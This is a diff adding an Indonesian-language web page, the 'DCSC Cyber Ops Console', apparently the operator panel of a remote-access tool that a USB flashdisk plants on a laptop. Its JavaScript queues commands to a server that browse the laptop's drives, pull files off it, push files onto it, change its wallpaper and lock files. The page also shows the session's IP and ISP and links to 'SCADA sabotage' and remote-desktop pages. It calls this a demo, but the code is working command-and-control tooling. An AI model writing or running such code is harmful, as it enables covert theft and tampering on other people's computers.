@@ -1,0 +1,306 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>DCSC Cyber Ops Console &mdash; NAS Dadakan</title>
+  <style>
+    :root {
+      --bg-base: #050a14;
+      --bg-panel: #0b1220;
+      --bg-elevated: #111a2e;
+      --border-subtle: rgba(56, 189, 248, 0.16);
+      --border-strong: rgba(56, 189, 248, 0.4);
+      --accent: #38bdf8;
+      --accent-deep: #0284c7;
+      --text-primary: #f8fafc;
+      --text-muted: #94a3b8;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body { background: radial-gradient(circle at top right, #0c1b36 0%, var(--bg-base) 55%); color: var(--text-primary); padding: 14px; display: flex; flex-direction: column; align-items: center; min-height: 100vh; }
+    .container { width: 100%; max-width: 560px; }
+
+    .topbar { display: flex; flex-direction: column; gap: 10px; margin-bottom: 14px; padding: 12px 14px; background: var(--bg-panel); border: 1px solid var(--border-subtle); border-radius: 14px; }
+    .brand-wrap { display: flex; align-items: center; justify-content: space-between; gap: 10px; }
+    .brand-left { display: flex; align-items: center; gap: 10px; min-width: 0; }
+    .brand-logo { width: 40px; height: 40px; border-radius: 9px; background: #f8fafc; padding: 3px; object-fit: contain; flex-shrink: 0; box-shadow: 0 2px 10px rgba(56, 189, 248, 0.25); }
+    .brand-title { font-size: 15px; font-weight: 900; letter-spacing: 0.03em; color: var(--text-primary); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+    .brand-title span { color: var(--accent); }
+    .brand-sub { font-size: 11px; color: var(--text-muted); margin-top: 1px; }
+    .live-pill { display: inline-flex; align-items: center; gap: 6px; padding: 4px 10px; border-radius: 999px; background: rgba(16, 185, 129, 0.12); border: 1px solid rgba(16, 185, 129, 0.35); color: #34d399; font-size: 11px; font-weight: 800; flex-shrink: 0; }
+    .live-dot { width: 7px; height: 7px; border-radius: 50%; background: #10b981; animation: pulse-dot 1.4s infinite; }
+    @keyframes pulse-dot { 0%, 100% { opacity: 1; } 50% { opacity: 0.35; } }
+
+    .top-nav { display: flex; flex-wrap: wrap; gap: 8px; width: 100%; }
+    .tab-btn { flex: 1 1 auto;; text-align: center;white-space: nowrap; padding: 9px 10px; border-radius: 10px; font-weight: 800; font-size: 12px; text-decoration: none; color: #fff; transition: background 0.15s ease; }
+    .tab-active { background: linear-gradient(135deg, var(--accent-deep), #0369a1); box-shadow: 0 4px 12px rgba(2, 132, 199, 0.35); }
+    .tab-inactive { background: var(--bg-elevated); color: var(--text-muted); border: 1px solid rgba(148, 163, 184, 0.12); }
+    .tab-inactive:hover { color: #fff; border-color: var(--border-strong); }
+
+    .nas-grid { display: grid; grid-template-columns: 1fr; gap: 14px; align-items: start; }
+    .col-stack { display: flex; flex-direction: column; gap: 14px; min-width: 0; }
+
+    .drives-bar { display: flex; flex-wrap: wrap; gap: 8px; width: 100%; }
+    .drive-btn { padding: 8px 13px; border-radius: 8px; font-size: 12px; font-weight: 800; text-decoration: none; color: #fff; display: flex; align-items: center; gap: 6px; }
+    .drive-active { background: #0369a1; border: 1.5px solid #38bdf8; }
+    .drive-inactive { background: var(--bg-elevated); border: 1px solid #334155; color: #cbd5e1; }
+
+    .card { background: var(--bg-panel); border: 1px solid var(--border-subtle); border-radius: 14px; padding: 16px; box-shadow: 0 10px 25px rgba(0, 0, 0, 0.45); }
+    .card-title { font-size: 12.5px; font-weight: 900; color: var(--accent); text-transform: uppercase; margin-bottom: 10px; letter-spacing: 0.05em; display: flex; align-items: center; gap: 8px; }
+
+    .upload-box { display: flex; flex-direction: column; gap: 10px; }
+    input[type="file"] { background: #050a14; border: 1px dashed #38bdf8; padding: 11px; border-radius: 8px; color: #cbd5e1; font-size: 12.5px; width: 100%; }
+    .btn-upload { background: linear-gradient(135deg, #16a34a, #15803d); color: #fff; border: none; padding: 11px; border-radius: 8px; font-weight: 800; font-size: 13px; cursor: pointer; text-align: center; }
+    .btn-upload:active { transform: scale(0.98); }
+
+    .alert-success { background: rgba(22, 163, 74, 0.2); border: 1px solid #16a34a; color: #86efac; padding: 10px; border-radius: 8px; font-size: 12.5px; text-align: center; }
+    .alert-err { background: rgba(220, 38, 38, 0.2); border: 1px solid #ef4444; color: #fca5a5; padding: 10px; border-radius: 8px; font-size: 12.5px; }
+
+    .file-list { display: flex; flex-direction: column; gap: 8px; max-height: 480px; overflow-y: auto; padding-right: 4px; }
+    .file-row { display: flex; justify-content: space-between; align-items: center; gap: 8px; background: var(--bg-elevated); border: 1px solid #1e293b; border-radius: 8px; padding: 9px 12px; }
+    .file-name { font-size: 13px; font-weight: 700; color: #e2e8f0; display: flex; align-items: center; gap: 8px; word-break: break-all; flex: 1; min-width: 0; }
+    .folder-link { color: #38bdf8; text-decoration: none; }
+    .file-size { font-size: 11px; color: #94a3af; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; margin: 0 8px; min-width: 60px; text-align: right; }
+    .btn-action { font-size: 11px; font-weight: 800; padding: 5px 10px; border-radius: 6px; text-decoration: none; color: #fff; text-align: center; white-space: nowrap; }
+    .btn-open { background: #0284c7; }
+    .btn-dl { background: #059669; }
+    .btn-back { display: inline-block; background: #334155; color: #fff; font-size: 12px; font-weight: 700; padding: 6px 14px; border-radius: 6px; text-decoration: none; margin-bottom: 10px; }
+
+    .curr-dir { font-size: 12px; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; color: #38bdf8; margin-bottom: 10px; word-break: break-all; background: #050a14; padding: 8px 12px; border-radius: 6px; border: 1px solid #1e293b; }
+
+    @media (min-width: 900px) {
+      body { padding: 20px 28px; }
+      .container { max-width: 1320px; }
+      .topbar { flex-direction: row; align-items: center; justify-content: space-between; padding: 12px 18px; }
+      .top-nav { width: auto; min-width: 440px; }
+      .nas-grid { grid-template-columns: 380px 1fr; gap: 18px; }
+      .file-list { max-height: calc(100vh - 270px); }
+    }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="topbar">
+    <div class="brand-wrap">
+      <div class="brand-left">
+        <img src="/assets/logo_dcsc.svg" alt="DCSC Logo" class="brand-logo">
+        <div>
+          <div class="brand-title"><span>DCSC</span> CYBER OPS CONSOLE</div>
+          <div class="brand-sub">NAS Dadakan &bull; Remote via Domain</div>
+        </div>
+      </div>
+      <div class="live-pill"><span class="live-dot"></span><span id="nas-conn">LIVE</span></div>
+    </div>
+
+    <div class="top-nav">
+      <a href="/" class="tab-btn tab-inactive">⚡ Sabotase SCADA</a>
+      <a href="/desktop" class="tab-btn tab-inactive">🖥️ Remote Desktop</a>
+      <a href="/nas" class="tab-btn tab-active">📁 NAS Dadakan</a>
+      <a href="/multi" class="tab-btn tab-inactive" id="tab-multi">🖥️ Multi Session</a>
+    </div>
+  </div>
+
+  <div class="toast-msg" id="nas-status" style="border-left-color:#38bdf8; color:#7dd3fc; background:#0b1220; border:1px solid #1e293b; border-left:3px solid #38bdf8; border-radius:8px; padding:8px 12px; margin-bottom:14px; font-size:12px;">Menghubungi sesi flashdisk...</div>
+
+  <div class="nas-grid">
+    <!-- KOLOM KIRI: DRIVE & UPLOAD -->
+    <div class="col-stack">
+      <div class="card">
+        <div class="card-title"><span>💾</span> PILIH DRIVE / PARTISI TARGET:</div>
+        <div class="drives-bar">
+          <div id="drives-bar" style="color:#94a3b8;padding:0.4rem;font-size:12px;">Memuat drive...</div>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title"><span>⬆️</span> UPLOAD FILE KE LAPTOP:</div>
+        <form id="upload-form" class="upload-box">
+          <input type="file" id="upload-file" required>
+          <button type="submit" class="btn-upload">💾 Kirim File via Domain</button>
+        </form>
+      </div>
+    </div>
+
+    <!-- KOLOM KANAN: FILE BROWSER -->
+    <div class="card">
+      <div class="card-title"><span>📂</span> JELAJAHI FILE &amp; FOLDER LAPTOP:</div>
+      
+      <div class="curr-dir" id="curr-dir">📁 Menunggu sesi...</div>
+      <div class="file-list" id="file-list">
+        <div style="color:#94a3af; font-size:12px; text-align:center; padding:16px;">(Menunggu flashdisk aktif)</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script src="/assets/session_common.js?v=4"></script>
+<script>
+  const $ = (id) => document.getElementById(id);
+  const esc = (s) => String(s).replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+  let currentPath = '';
+  let busy = false;
+
+  async function sendCommand(cmd, params) {
+    const res = await fetch('/api/remote/command', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ cmd, params })
+    });
+    const d = await res.json();
+    if (!d.ok) throw new Error('Gagal mengantre perintah.');
+    return d.id;
+  }
+
+  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+  async function waitResult(id, tries = 30) {
+    for (let i = 0; i < tries; i++) {
+      const res = await fetch('/api/remote/result?id=' + id);
+      const d = await res.json();
+      if (d.result) return d.result;
+      await sleep(250);
+    }
+    return { ok: false, error: 'Flashdisk tidak merespons (cek koneksi deme).' };
+  }
+  async function runCommand(cmd, params) {
+    const id = await sendCommand(cmd, params);
+    return waitResult(id);
+  }
+
+  function fmtSize(n) {
+    if (!n) return '—';
+    if (n < 1024) return n + ' B';
+    if (n < 1048576) return (n / 1024).toFixed(1) + ' KB';
+    return (n / 1048576).toFixed(1) + ' MB';
+  }
+
+  function renderListing(data) {
+    currentPath = data.path || '';
+    $('curr-dir').textContent = '📁 ' + (currentPath || 'PILIH DRIVE');
+
+    const drives = $('drives-bar');
+    if (data.drives && data.drives.length) {
+      drives.innerHTML = data.drives.map((d) =>
+        '<button class="drive-btn drive-inactive" onclick="loadNas(' + JSON.stringify(d).replace(/"/g, '&quot;') + ')">💾 ' + esc(d) + '</button>'
+      ).join('');
+    } else {
+      drives.innerHTML = '<span style="font-size:12px"> drive saat ini: ' + esc(currentPath) + '</span>';
+    }
+
+    const list = $('file-list');
+    const rows = data.entries || [];
+    if (!rows.length) {
+      list.innerHTML = '<div style="color:#94a3af;font-size:12px;text-align:center;padding:16px;">(folder kosong)</div>';
+      return;
+    }
+    list.innerHTML = rows.map((it) => {
+      const p = JSON.stringify(it.path).replace(/"/g, '&quot;');
+      const name = it.is_dir
+        ? '<button class="folder-link" style="background:none;border:none;cursor:pointer;font-size:13px;font-weight:700;padding:0" onclick="loadNas(' + p + ')">📁 ' + esc(it.name) + '</button>'
+        : '📄 ' + esc(it.name);
+      const actions = it.is_dir
+        ? '<button class="btn-action btn-open" onclick="loadNas(' + p + ')">Buka ➔</button>'
+        : '<button class="btn-action btn-open" onclick="sendNasImg(\'show\',' + p + ')">🖥️ Tampilkan</button>' +
+          '<button class="btn-action btn-open" onclick="sendNasImg(\'wallpaper\',' + p + ')">🖼️ Wallpaper</button>' +
+          '<button class="btn-action btn-open" onclick="toggleFileLock(\'lock\',' + p + ')">🔒 Kunci</button>' +
+          '<button class="btn-action btn-open" onclick="toggleFileLock(\'unlock\',' + p + ')">🔓 Buka</button>' +
+          '<button class="btn-action btn-dl" onclick="downloadFile(' + p + ')">⬇ Unduh</button>';
+      return '<div class="file-row"><span class="file-name">' + name + '</span>' +
+        '<span class="file-size">' + (it.is_dir ? 'DIR' : fmtSize(it.size)) + '</span>' +
+        '<span style="display:flex;gap:5px;flex-wrap:wrap;justify-content:flex-end">' + actions + '</span></div>';
+    }).join('');
+  }
+
+  async function loadNas(path) {
+    if (busy) return;
+    busy = true;
+    $('nas-status').textContent = 'Membaca folder dari flashdisk...';
+    try {
+      const res = await runCommand('nas_list', { path: path || '' });
+      if (res.ok) {
+        renderListing(res.data || {});
+        $('nas-status').textContent = '✅ Terhubung ke sesi flashdisk via domain.';
+        $('nas-conn').textContent = 'LIVE';
+      } else {
+        $('nas-status').textContent = '⚠️ ' + (res.error || 'Gagal membaca folder.');
+        $('nas-conn').textContent = 'OFFLINE';
+      }
+    } catch (e) {
+      $('nas-status').textContent = '⚠️ ' + e.message;
+      $('nas-conn').textContent = 'ERROR';
+    }
+    busy = false;
+  }
+
+  async function sendNasImg(act, filePath) {
+    if (navigator.vibrate) navigator.vibrate(50);
+    try {
+      const res = await runCommand('image', { act, f: filePath });
+      alert(res.ok ? '✔ Perintah image terkirim ke laptop.' : '⚠️ ' + (res.error || 'Gagal.'));
+    } catch (e) { alert('⚠️ ' + e.message); }
+  }
+
+  async function toggleFileLock(act, filePath) {
+    if (navigator.vibrate) navigator.vibrate(60);
+    try {
+      const res = await runCommand('file_lock', { act, f: filePath });
+      alert(res.ok ? (act === 'lock' ? '🔒 File dikunci.' : '🔓 File dibuka.') : '⚠️ ' + (res.error || 'Gagal.'));
+      loadNas(currentPath);
+    } catch (e) { alert('⚠️ ' + e.message); }
+  }
+
+  async function downloadFile(path) {
+    try {
+      const res = await runCommand('nas_download', { path });
+      if (!res.ok || !res.data || !res.data.b64) throw new Error(res.error || 'Gagal mengunduh.');
+      const bin = atob(res.data.b64);
+      const bytes = new Uint8Array(bin.length);
+      for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+      const url = URL.createObjectURL(new Blob([bytes]));
+      const a = document.createElement('a');
+      a.href = url; a.download = res.data.filename || 'download';
+      a.click();
+      URL.revokeObjectURL(url);
+    } catch (e) { alert('⚠️ ' + e.message); }
+  }
+
+  $('upload-form').addEventListener('submit', function(e) {
+    e.preventDefault();
+    const file = $('upload-file').files[0];
+    if (!file) return;
+    if (file.size > 3 * 1024 * 1024) { alert('Maksimal 3 MB per file.'); return; }
+    const reader = new FileReader();
+    reader.onload = async function() {
+      const b64 = String(reader.result).split(',')[1];
+      $('nas-status').textContent = 'Mengirim ' + file.name + ' ke flashdisk...';
+      try {
+        const res = await runCommand('nas_upload', { filename: file.name, b64, target_dir: currentPath });
+        alert(res.ok ? '✅ ' + file.name + ' tersimpan di laptop.' : '⚠️ ' + (res.error || 'Gagal.'));
+        loadNas(currentPath);
+      } catch (err) { alert('⚠️ ' + err.message); }
+    };
+    reader.readAsDataURL(file);
+  });
+
+  setInterval(async function() {
+    try {
+      const d = await (await fetch('/api/session')).json();
+      if (!d.active && $('nas-conn').textContent !== 'OFFLINE') {
+        $('nas-status').textContent = 'Menunggu flashdisk dicolok dan demo dijalankan...';
+        $('nas-conn').textContent = 'OFFLINE';
+      }
+    } catch (e) {}
+  }, 3000);
+
+  fetch('/api/session').then(r => r.json()).then(d => {
+    if (d && d.label) {
+      const el = document.querySelector('.brand-sub');
+      if (el) el.textContent = 'NAS Dadakan • Sesi: ' + d.label + ' • Remote via Domain' +
+        (d.ip ? ' • 🌐 ' + (d.isp || 'ISP ?') + ' (' + d.ip + ')' : '');
+    }
+  }).catch(() => {});
+
+  loadNas('');
+</script>
+</body>
+</html>
